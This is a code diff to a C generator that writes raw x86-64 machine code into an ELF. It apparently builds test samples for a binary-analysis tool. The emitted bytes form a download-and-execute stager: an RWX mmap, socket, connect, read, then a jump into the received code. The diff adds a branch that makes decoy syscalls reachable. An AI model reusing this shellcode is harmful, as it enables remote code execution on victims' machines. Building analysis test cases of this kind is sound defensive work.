@@ -19,9 +19,13 @@ struct at { uint32_t mmap, sock, conn, sleep, read, jmp; };
 
 static void build(struct rawelf *e, struct at *o)
 {
-	uint32_t jok, ok, i;
+	uint32_t jok, ok, i, jnoise, noise;
 
 	re_init(e, 1);
+	/* FLIP 2026-11-30 (owner D3: code no path reaches is not decoded by any reader): the noise behind `jmp rsi` was reached by no path, so it is entered
+	 * by a branch at the start (test eax,eax; jz noise) - the stager's own code and order are unchanged and the noise is still last in address order */
+	re_b(e, "85 c0 0f 84 00 00 00 00");
+	jnoise = re_here(e) - 4u;
 	re_b(e, "58 0f 05");                                                     /* pop rax; syscall: a number no one can read - a node with no capability */
 	re_b(e, "31 ff be 00 10 00 00 ba 07 00 00 00 41 ba 22 00 00 00 49 c7 c0 ff ff ff ff 45 31 c9 b8 09 00 00 00");
 	o->mmap = re_here(e);
@@ -43,6 +47,9 @@ static void build(struct rawelf *e, struct at *o)
 	re_b(e, "0f 05");                                                       /* read: the number is connect's 0 */
 	o->jmp = re_here(e);
 	re_b(e, "ff e6");                                                       /* jmp rsi */
+	noise = re_here(e);
+	e->b[jnoise] = (uint8_t)(noise - (jnoise + 4u));
+	e->b[jnoise + 1u] = (uint8_t)((noise - (jnoise + 4u)) >> 8);
 	for (i = 0; i < 6u; i++)                                                /* the noise: sockets nothing uses */
 		re_b(e, "bf 02 00 00 00 be 01 00 00 00 31 d2 b8 29 00 00 00 0f 05");
 	re_fix8(e, jok, ok);
